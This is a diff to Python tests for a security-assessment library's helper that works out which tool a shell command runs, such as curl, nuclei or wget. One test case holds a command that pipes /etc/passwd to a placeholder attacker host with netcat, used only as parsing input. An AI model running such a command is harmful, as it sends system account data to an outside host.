@@ -876,7 +876,8 @@ def test_kali_exec_passthrough_carries_full_command(monkeypatch):
         ]
     )
     assert captured["cmd"] == ["curl", "-sS", "https://example.com/health"]
-    assert captured["kwargs"]["tool_name"] == "curl"
+    # kali_exec derives the tool name from the command, as `kali job start` does.
+    assert captured["kwargs"].get("tool_name") is None
 
 
 # ──────────────────────────────────────────────────────────────────────────
@@ -2685,7 +2686,21 @@ def test_derive_tool_name_pipe_picks_last_stage():
     cases = [
         (["bash", "-c", "cat /etc/passwd | nc attacker 4444"], "nc"),
         (["bash", "-c", "tool1 | tool2 | tool3"], "tool3"),
-        (["sh", "-c", "curl -s https://x | jq .data | tee out.json"], "tee"),
+        # Text filters downstream of the request are not the operator-meaningful tool.
+        (["sh", "-c", "curl -s https://x | jq .data | tee out.json"], "curl"),
+        (["sh", "-c", "curl -s https://x | head -c 2000"], "curl"),
+        (["bash", "-c", "cat a.txt | grep b"], "grep"),
+    ]
+    for cmd, expected in cases:
+        assert kali._derive_tool_name(cmd) == expected, f"{cmd!r}"
+
+
+def test_derive_tool_name_reads_combined_shell_command_flags():
+    kali = _import("assess.lib.kali")
+    cases = [
+        (["bash", "-lc", "curl -sS https://x"], "curl"),
+        (["sh", "-ec", "nuclei -u https://x"], "nuclei"),
+        (["/bin/bash", "-xc", "wget -qO- https://x | head"], "wget"),
     ]
     for cmd, expected in cases:
         assert kali._derive_tool_name(cmd) == expected, f"{cmd!r}"
